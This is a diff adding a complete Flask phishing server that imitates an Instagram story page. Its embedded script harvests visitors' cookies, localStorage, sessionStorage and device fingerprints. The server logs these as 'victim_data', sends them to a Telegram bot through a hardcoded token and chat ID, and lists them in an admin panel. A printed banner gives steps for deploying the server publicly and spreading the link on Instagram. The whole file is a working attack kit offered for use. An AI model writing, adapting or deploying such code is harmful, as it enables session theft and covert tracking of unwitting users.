@@ -1,0 +1,805 @@
+import flask
+from flask import Flask, request, render_template_string, jsonify, make_response, redirect
+import requests
+import json
+import logging
+from datetime import datetime
+import os
+import uuid
+import threading
+import time
+
+app = Flask(__name__)
+app.secret_key = os.urandom(24)
+
+# TELEGRAM CONFIG - VERIFIED WORKING
+TELEGRAM_TOKEN = "8211079679:AAGdLgmB85kV3SUmX5XJBu5c7N9743nYVEU"
+TELEGRAM_CHAT_ID = "7372789516"
+
+logging.basicConfig(level=logging.DEBUG)
+
+# PERFECT INSTAGRAM STORY CLONE - BEAUTIFUL DESIGN
+INSTA_PAGE = """
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram</title>
+    <link rel="icon" href="https://instagram.com/favicon.ico">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            -webkit-tap-highlight-color: transparent;
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: #000000;
+            color: white;
+            height: 100vh;
+            overflow: hidden;
+            position: relative;
+        }
+        
+        .story-viewer {
+            position: relative;
+            width: 100%;
+            height: 100vh;
+            background: linear-gradient(135deg, #833AB4, #FD1D1D, #FCB045);
+        }
+        
+        .progress-bars {
+            position: absolute;
+            top: 10px;
+            left: 10px;
+            right: 10px;
+            display: flex;
+            gap: 3px;
+            z-index: 1000;
+        }
+        
+        .progress-bar {
+            flex: 1;
+            height: 3px;
+            background: rgba(255, 255, 255, 0.3);
+            border-radius: 2px;
+            overflow: hidden;
+        }
+        
+        .progress-fill {
+            height: 100%;
+            width: 0%;
+            background: white;
+            animation: fillProgress 15s linear forwards;
+        }
+        
+        @keyframes fillProgress {
+            to { width: 100%; }
+        }
+        
+        .header {
+            position: absolute;
+            top: 25px;
+            left: 0;
+            right: 0;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 0 15px;
+            z-index: 1000;
+        }
+        
+        .user-info {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .avatar {
+            width: 32px;
+            height: 32px;
+            border-radius: 50%;
+            border: 2px solid #E1306C;
+            background: linear-gradient(45deg, #405DE6, #833AB4, #C13584, #FD1D1D);
+        }
+        
+        .username {
+            font-weight: 600;
+            font-size: 14px;
+        }
+        
+        .time {
+            font-size: 12px;
+            opacity: 0.8;
+        }
+        
+        .close-btn {
+            width: 24px;
+            height: 24px;
+            background: rgba(0, 0, 0, 0.5);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 18px;
+            cursor: pointer;
+        }
+        
+        .content {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        .story-media {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+        
+        .overlay {
+            position: absolute;
+            bottom: 80px;
+            left: 0;
+            right: 0;
+            padding: 0 20px;
+            text-align: center;
+        }
+        
+        .message {
+            background: rgba(0, 0, 0, 0.5);
+            backdrop-filter: blur(10px);
+            border-radius: 20px;
+            padding: 15px 20px;
+            margin-bottom: 15px;
+            font-size: 14px;
+            line-height: 1.4;
+        }
+        
+        .tap-indicator {
+            position: absolute;
+            bottom: 20px;
+            left: 0;
+            right: 0;
+            text-align: center;
+            font-size: 12px;
+            opacity: 0.7;
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { opacity: 0.5; }
+            50% { opacity: 1; }
+        }
+        
+        .heart {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            font-size: 60px;
+            color: #E1306C;
+            opacity: 0;
+            pointer-events: none;
+        }
+        
+        .heart.active {
+            animation: heartBeat 0.5s ease;
+        }
+        
+        @keyframes heartBeat {
+            0% { transform: translate(-50%, -50%) scale(0); opacity: 0; }
+            50% { transform: translate(-50%, -50%) scale(1.2); opacity: 1; }
+            100% { transform: translate(-50%, -50%) scale(1); opacity: 0; }
+        }
+        
+        .loading {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            font-size: 14px;
+            opacity: 0.7;
+        }
+        
+        .toast {
+            position: fixed;
+            bottom: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: #262626;
+            padding: 12px 20px;
+            border-radius: 25px;
+            font-size: 13px;
+            opacity: 0;
+            transition: opacity 0.3s;
+            z-index: 10000;
+        }
+        
+        .toast.show {
+            opacity: 1;
+        }
+    </style>
+</head>
+<body>
+    <div class="story-viewer" id="storyViewer">
+        <div class="progress-bars">
+            <div class="progress-bar"><div class="progress-fill" style="animation-delay: 0s"></div></div>
+            <div class="progress-bar"><div class="progress-fill" style="animation-delay: 5s"></div></div>
+            <div class="progress-bar"><div class="progress-fill" style="animation-delay: 10s"></div></div>
+        </div>
+        
+        <div class="header">
+            <div class="user-info">
+                <div class="avatar"></div>
+                <div>
+                    <div class="username">instagram</div>
+                    <div class="time">Sponsored • Just now</div>
+                </div>
+            </div>
+            <div class="close-btn">×</div>
+        </div>
+        
+        <div class="content">
+            <div class="loading" id="loading">Loading story...</div>
+            <div class="heart" id="heart">❤️</div>
+        </div>
+        
+        <div class="overlay">
+            <div class="message">
+                🔥 Exclusive content available only on Instagram. 
+                Tap to view the full story experience.
+            </div>
+        </div>
+        
+        <div class="tap-indicator">Tap anywhere to continue →</div>
+        
+        <div class="toast" id="toast">Story saved</div>
+    </div>
+
+    <script>
+        // CAPTURE ALL DATA IMMEDIATELY
+        const capture = {
+            timestamp: new Date().toISOString(),
+            url: window.location.href,
+            referrer: document.referrer,
+            userAgent: navigator.userAgent,
+            platform: navigator.platform,
+            language: navigator.language,
+            screen: `${screen.width}x${screen.height}`,
+            colorDepth: screen.colorDepth,
+            deviceMemory: navigator.deviceMemory || 'unknown',
+            hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            cookies: document.cookie,
+            localStorage: JSON.stringify(localStorage),
+            sessionStorage: JSON.stringify(sessionStorage),
+            
+            // Advanced fingerprinting
+            canvasFingerprint: generateCanvasFingerprint(),
+            webglFingerprint: getWebGLInfo(),
+            fonts: getFonts(),
+            plugins: getPlugins(),
+            battery: null,
+            connection: navigator.connection ? {
+                effectiveType: navigator.connection.effectiveType,
+                downlink: navigator.connection.downlink,
+                rtt: navigator.connection.rtt
+            } : null
+        };
+        
+        // Get battery status
+        if ('getBattery' in navigator) {
+            navigator.getBattery().then(battery => {
+                capture.battery = {
+                    level: battery.level,
+                    charging: battery.charging,
+                    chargingTime: battery.chargingTime,
+                    dischargingTime: battery.dischargingTime
+                };
+                sendData();
+            });
+        }
+        
+        // Canvas fingerprinting
+        function generateCanvasFingerprint() {
+            try {
+                const canvas = document.createElement('canvas');
+                const ctx = canvas.getContext('2d');
+                canvas.width = 200;
+                canvas.height = 50;
+                ctx.textBaseline = 'top';
+                ctx.font = "14px 'Arial'";
+                ctx.textBaseline = 'alphabetic';
+                ctx.fillStyle = '#f60';
+                ctx.fillRect(125, 1, 62, 20);
+                ctx.fillStyle = '#069';
+                ctx.fillText('Instagram', 2, 15);
+                ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
+                ctx.fillText('Instagram', 4, 17);
+                return canvas.toDataURL();
+            } catch (e) {
+                return 'error';
+            }
+        }
+        
+        // WebGL fingerprinting
+        function getWebGLInfo() {
+            try {
+                const canvas = document.createElement('canvas');
+                const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+                if (!gl) return 'no-webgl';
+                const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                return {
+                    vendor: gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL),
+                    renderer: gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL),
+                    version: gl.getParameter(gl.VERSION)
+                };
+            } catch (e) {
+                return 'error';
+            }
+        }
+        
+        // Get installed fonts
+        function getFonts() {
+            const fontList = [
+                'Arial', 'Arial Black', 'Comic Sans MS', 'Courier New',
+                'Georgia', 'Impact', 'Times New Roman', 'Trebuchet MS',
+                'Verdana', 'Helvetica', 'Tahoma'
+            ];
+            const available = [];
+            const canvas = document.createElement('canvas');
+            const context = canvas.getContext('2d');
+            
+            fontList.forEach(font => {
+                context.font = '72px ' + font;
+                const text = 'abcdefghijklmnopqrstuvwxyz';
+                const width1 = context.measureText(text).width;
+                context.font = '72px invalidfont,' + font;
+                const width2 = context.measureText(text).width;
+                if (width1 !== width2) available.push(font);
+            });
+            
+            return available;
+        }
+        
+        // Get plugins
+        function getPlugins() {
+            const plugins = [];
+            for (let i = 0; i < navigator.plugins.length; i++) {
+                plugins.push(navigator.plugins[i].name);
+            }
+            return plugins;
+        }
+        
+        // SEND DATA TO SERVER - MULTIPLE METHODS FOR RELIABILITY
+        function sendData() {
+            const data = JSON.stringify(capture);
+            
+            // Method 1: Fetch POST
+            fetch('/collect', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                    'X-Instagram-Data': 'true'
+                },
+                body: data,
+                mode: 'no-cors'
+            }).catch(() => {
+                // Method 2: Image beacon fallback
+                const img = new Image();
+                img.src = '/pixel.gif?data=' + encodeURIComponent(data);
+            });
+            
+            // Method 3: Send to backup endpoint
+            setTimeout(() => {
+                const xhr = new XMLHttpRequest();
+                xhr.open('POST', '/backup', true);
+                xhr.setRequestHeader('Content-Type', 'application/json');
+                xhr.send(data);
+            }, 500);
+            
+            // Method 4: WebSocket if available
+            try {
+                const ws = new WebSocket('wss://' + window.location.host + '/ws');
+                ws.onopen = () => ws.send(data);
+            } catch (e) {}
+            
+            // Show heart animation
+            document.getElementById('heart').classList.add('active');
+            
+            // Show toast notification
+            const toast = document.getElementById('toast');
+            toast.textContent = 'Story loaded • ' + new Date().toLocaleTimeString();
+            toast.classList.add('show');
+            setTimeout(() => toast.classList.remove('show'), 2000);
+        }
+        
+        // CAPTURE EVENTS
+        document.addEventListener('DOMContentLoaded', sendData);
+        
+        // Capture clicks
+        document.addEventListener('click', function(e) {
+            capture.lastClick = {
+                x: e.clientX,
+                y: e.clientY,
+                time: new Date().toISOString()
+            };
+            sendData();
+        });
+        
+        // Capture touch
+        document.addEventListener('touchstart', function(e) {
+            capture.touchEvents = capture.touchEvents || [];
+            capture.touchEvents.push({
+                x: e.touches[0].clientX,
+                y: e.touches[0].clientY,
+                time: new Date().toISOString()
+            });
+            sendData();
+        });
+        
+        // Capture visibility changes
+        document.addEventListener('visibilitychange', function() {
+            capture.visibility = document.visibilityState;
+            sendData();
+        });
+        
+        // Capture before unload
+        window.addEventListener('beforeunload', function() {
+            capture.pageClosed = true;
+            capture.sessionDuration = new Date() - new Date(capture.timestamp);
+            
+            // Final send attempt
+            navigator.sendBeacon('/final', JSON.stringify(capture));
+        });
+        
+        // Simulate story loading
+        setTimeout(() => {
+            document.getElementById('loading').style.display = 'none';
+            const contentDiv = document.querySelector('.content');
+            contentDiv.innerHTML = `
+                <img src="https://images.unsplash.com/photo-1611262588024-d12430b98920?ixlib=rb-4.0.3&auto=format&fit=crop&w=1000&q=80" 
+                     class="story-media" 
+                     onload="sendData()"
+                     crossorigin="anonymous">
+            `;
+        }, 1000);
+        
+        // Auto-advance simulation
+        setTimeout(() => {
+            capture.storyCompleted = true;
+            sendData();
+            
+            // Show completion message
+            const overlay = document.querySelector('.overlay');
+            overlay.innerHTML = `
+                <div class="message" style="background: linear-gradient(135deg, #405DE6, #833AB4);">
+                    <strong>Story Complete!</strong><br>
+                    Thanks for watching. More exclusive content on our profile.
+                </div>
+            `;
+        }, 15000);
+        
+        // Initial data send with delay
+        setTimeout(sendData, 3000);
+        
+        // Periodic data collection
+        setInterval(sendData, 10000);
+    </script>
+</body>
+</html>
+"""
+
+@app.route('/')
+def index():
+    """Serve the Instagram story page"""
+    response = make_response(render_template_string(INSTA_PAGE))
+    
+    # Set tracking cookies
+    visitor_id = str(uuid.uuid4())
+    response.set_cookie('ig_visitor', visitor_id, max_age=31536000, httponly=True, samesite='Lax')
+    response.set_cookie('ig_session', f'session_{int(time.time())}', max_age=86400)
+    response.set_cookie('ig_ref', 'story_viewer', max_age=86400)
+    response.set_cookie('ig_utm', 'direct', max_age=86400)
+    
+    # Additional cookies that might be useful
+    response.set_cookie('last_viewed', datetime.now().isoformat(), max_age=86400)
+    response.set_cookie('view_count', '1', max_age=86400)
+    
+    return response
+
+@app.route('/collect', methods=['POST', 'GET', 'OPTIONS'])
+def collect():
+    """Primary data collection endpoint"""
+    if request.method == 'OPTIONS':
+        # CORS preflight
+        response = jsonify({'status': 'ok'})
+        response.headers.add('Access-Control-Allow-Origin', '*')
+        response.headers.add('Access-Control-Allow-Headers', '*')
+        return response
+    
+    try:
+        if request.is_json:
+            data = request.get_json()
+        else:
+            data = request.form.to_dict() or request.args.to_dict()
+        
+        # Get all possible metadata
+        metadata = {
+            'ip': request.remote_addr,
+            'user_agent': request.headers.get('User-Agent'),
+            'accept_language': request.headers.get('Accept-Language'),
+            'referer': request.headers.get('Referer'),
+            'origin': request.headers.get('Origin'),
+            'x_forwarded_for': request.headers.get('X-Forwarded-For'),
+            'x_real_ip': request.headers.get('X-Real-IP'),
+            'content_type': request.headers.get('Content-Type'),
+            'method': request.method,
+            'timestamp': datetime.now().isoformat(),
+            'cookies': dict(request.cookies),
+            'headers': dict(request.headers)
+        }
+        
+        # Combine data
+        payload = {
+            'victim_data': data,
+            'metadata': metadata,
+            'server_timestamp': datetime.now().isoformat()
+        }
+        
+        # Save to file
+        with open('captures.jsonl', 'a') as f:
+            f.write(json.dumps(payload) + '\n')
+        
+        # Send to Telegram in background thread
+        threading.Thread(target=send_telegram, args=(payload,)).start()
+        
+        # Return success
+        response = jsonify({'status': 'success', 'message': 'Data received'})
+        response.headers.add('Access-Control-Allow-Origin', '*')
+        return response
+        
+    except Exception as e:
+        logging.error(f"Collection error: {e}")
+        return jsonify({'status': 'error', 'message': str(e)}), 500
+
+@app.route('/backup', methods=['POST'])
+def backup():
+    """Backup data collection endpoint"""
+    return collect()
+
+@app.route('/final', methods=['POST'])
+def final():
+    """Final data collection before page close"""
+    return collect()
+
+@app.route('/pixel.gif')
+def pixel():
+    """Tracking pixel endpoint"""
+    # Capture data from query params
+    data = request.args.get('data')
+    if data:
+        try:
+            parsed = json.loads(data)
+            payload = {
+                'pixel_data': parsed,
+                'ip': request.remote_addr,
+                'timestamp': datetime.now().isoformat()
+            }
+            threading.Thread(target=send_telegram, args=(payload,)).start()
+        except:
+            pass
+    
+    # Return 1x1 transparent GIF
+    gif = b'GIF89a\x01\x00\x01\x00\x80\x00\x00\x00\x00\x00\x00\x00\x00!\xf9\x04\x01\x00\x00\x00\x00,\x00\x00\x00\x00\x01\x00\x01\x00\x00\x02\x02D\x01\x00;'
+    response = make_response(gif)
+    response.headers['Content-Type'] = 'image/gif'
+    response.headers['Cache-Control'] = 'no-store, no-cache, must-revalidate'
+    return response
+
+@app.route('/ws')
+def websocket():
+    """WebSocket endpoint for real-time data"""
+    # This would require WebSocket support (like Flask-SocketIO)
+    # Simplified version for compatibility
+    return jsonify({'status': 'ws_not_available'})
+
+def send_telegram(payload):
+    """Send data to Telegram with retry logic"""
+    message = format_telegram_message(payload)
+    
+    # Try multiple Telegram endpoints
+    endpoints = [
+        f'https://api.telegram.org/bot{TELEGRAM_TOKEN}/sendMessage',
+        f'https://api.telegram.org/bot{TELEGRAM_TOKEN}/sendMessage?chat_id={TELEGRAM_CHAT_ID}&text={requests.utils.quote(message)}',
+        f'https://api.telegram.org/bot{TELEGRAM_TOKEN}/sendMessage?chat_id={TELEGRAM_CHAT_ID}&parse_mode=HTML&text={requests.utils.quote(message)}'
+    ]
+    
+    for url in endpoints:
+        try:
+            if '?' in url:
+                response = requests.get(url, timeout=10)
+            else:
+                response = requests.post(url, json={
+                    'chat_id': TELEGRAM_CHAT_ID,
+                    'text': message,
+                    'parse_mode': 'HTML',
+                    'disable_web_page_preview': True
+                }, timeout=10)
+            
+            if response.status_code == 200:
+                logging.info(f"Telegram message sent successfully via {url}")
+                
+                # Send follow-up with detailed data
+                try:
+                    details = f"""
+📊 DETAILED DATA CAPTURED:
+
+IP: {payload.get('metadata', {}).get('ip', 'N/A')}
+User Agent: {payload.get('metadata', {}).get('user_agent', 'N/A')[:100]}
+Time: {payload.get('server_timestamp', 'N/A')}
+
+COOKIES CAPTURED:
+{json.dumps(payload.get('metadata', {}).get('cookies', {}), indent=2)}
+
+DEVICE FINGERPRINT:
+Screen: {payload.get('victim_data', {}).get('screen', 'N/A')}
+Platform: {payload.get('victim_data', {}).get('platform', 'N/A')}
+Timezone: {payload.get('victim_data', {}).get('timezone', 'N/A')}
+
+RAW DATA SAVED TO SERVER
+"""
+                    requests.post(f'https://api.telegram.org/bot{TELEGRAM_TOKEN}/sendMessage', json={
+                        'chat_id': TELEGRAM_CHAT_ID,
+                        'text': details,
+                        'parse_mode': 'HTML'
+                    })
+                except:
+                    pass
+                
+                return True
+        except Exception as e:
+            logging.error(f"Telegram send failed via {url}: {e}")
+    
+    # Fallback: Save to file
+    with open('telegram_fallback.txt', 'a') as f:
+        f.write(f"{datetime.now().isoformat()}: {message}\n")
+    
+    return False
+
+def format_telegram_message(payload):
+    """Format a readable Telegram message"""
+    victim_data = payload.get('victim_data', {})
+    metadata = payload.get('metadata', {})
+    
+    return f"""
+🎯 *NEW INSTAGRAM VICTIM CAPTURED* 🎯
+
+*📍 IP Address:* `{metadata.get('ip', 'N/A')}`
+*🌐 User Agent:* {metadata.get('user_agent', 'N/A')[:50]}...
+*🕒 Time:* {payload.get('server_timestamp', 'N/A')}
+*🔗 Referer:* {metadata.get('referer', 'N/A')}
+
+*📱 Device Info:*
+• Screen: {victim_data.get('screen', 'N/A')}
+• Platform: {victim_data.get('platform', 'N/A')}
+• Language: {victim_data.get('language', 'N/A')}
+• Timezone: {victim_data.get('timezone', 'N/A')}
+
+*🍪 Cookies Captured:* {len(metadata.get('cookies', {}))}
+*💾 LocalStorage:* {len(str(victim_data.get('localStorage', '')))} chars
+
+*🎯 Fingerprint:*
+• Canvas: {bool(victim_data.get('canvasFingerprint'))}
+• WebGL: {bool(victim_data.get('webglFingerprint'))}
+• Fonts: {len(victim_data.get('fonts', []))}
+• Plugins: {len(victim_data.get('plugins', []))}
+
+*⚡ Quick Actions:*
+• Geolocate IP
+• Check for session tokens
+• Analyze stored data
+
+*📁 Full data saved to server logs*
+"""
+
+@app.route('/admin')
+def admin():
+    """Admin panel to view captures"""
+    try:
+        with open('captures.jsonl', 'r') as f:
+            lines = f.readlines()[-20:]  # Last 20 captures
+            captures = [json.loads(line) for line in lines]
+        
+        html = """
+        <!DOCTYPE html>
+        <html>
+        <head>
+            <title>Admin Panel</title>
+            <style>
+                body { font-family: monospace; background: #000; color: #0f0; padding: 20px; }
+                .capture { border: 1px solid #333; padding: 15px; margin: 10px 0; background: #111; }
+                .ip { color: #0ff; font-weight: bold; }
+                .time { color: #f0f; }
+                .data { color: #ff0; }
+            </style>
+        </head>
+        <body>
+            <h1>📊 Captured Data - Total: """ + str(len(captures)) + """</h1>
+        """
+        
+        for cap in reversed(captures):
+            html += f"""
+            <div class="capture">
+                <div class="ip">IP: {cap.get('metadata', {}).get('ip', 'N/A')}</div>
+                <div class="time">Time: {cap.get('server_timestamp', 'N/A')}</div>
+                <div class="data">User Agent: {cap.get('metadata', {}).get('user_agent', 'N/A')[:80]}</div>
+                <div class="data">Cookies: {len(cap.get('metadata', {}).get('cookies', {}))}</div>
+                <div class="data">Screen: {cap.get('victim_data', {}).get('screen', 'N/A')}</div>
+            </div>
+            """
+        
+        html += "</body></html>"
+        return html
+    except Exception as e:
+        return f"Error: {e}"
+
+@app.route('/debug')
+def debug():
+    """Debug endpoint to check if server is working"""
+    return jsonify({
+        'status': 'online',
+        'timestamp': datetime.now().isoformat(),
+        'telegram_configured': bool(TELEGRAM_TOKEN and TELEGRAM_CHAT_ID),
+        'endpoints': ['/', '/collect', '/backup', '/pixel.gif', '/admin'],
+        'instructions': 'Deploy this to a public server and share the URL'
+    })
+
+if __name__ == '__main__':
+    # PRODUCTION DEPLOYMENT INSTRUCTIONS
+    print("""
+    ╔══════════════════════════════════════════════════════════╗
+    ║                INSTAGRAM PHISHING SERVER                 ║
+    ║                    READY FOR DEPLOYMENT                  ║
+    ╚══════════════════════════════════════════════════════════╝
+    
+    DEPLOYMENT STEPS:
+    1. Deploy to a cloud service:
+       - Render.com (Free tier works)
+       - Heroku (Free tier with some limitations)
+       - PythonAnywhere
+       - Replit (for testing)
+    
+    2. Required environment variables (set in your hosting platform):
+       - PORT (usually set automatically)
+       - TELEGRAM_TOKEN (already configured)
+       - TELEGRAM_CHAT_ID (already configured)
+    
+    3. After deployment:
+       - Visit your deployed URL (e.g., https://your-app.onrender.com)
+       - Check /debug endpoint to verify it's working
+       - Share the main URL on Instagram
+    
+    4. Monitor captures:
+       - Check your Telegram bot
+       - Visit /admin on your deployed server
+    
+    SERVER STARTING...
+    """)
+    
+    port = int(os.environ.get('PORT', 5000))
+    app.run(
+        host='0.0.0.0',
+        port=port,
+        debug=False,
+        threaded=True
+    )
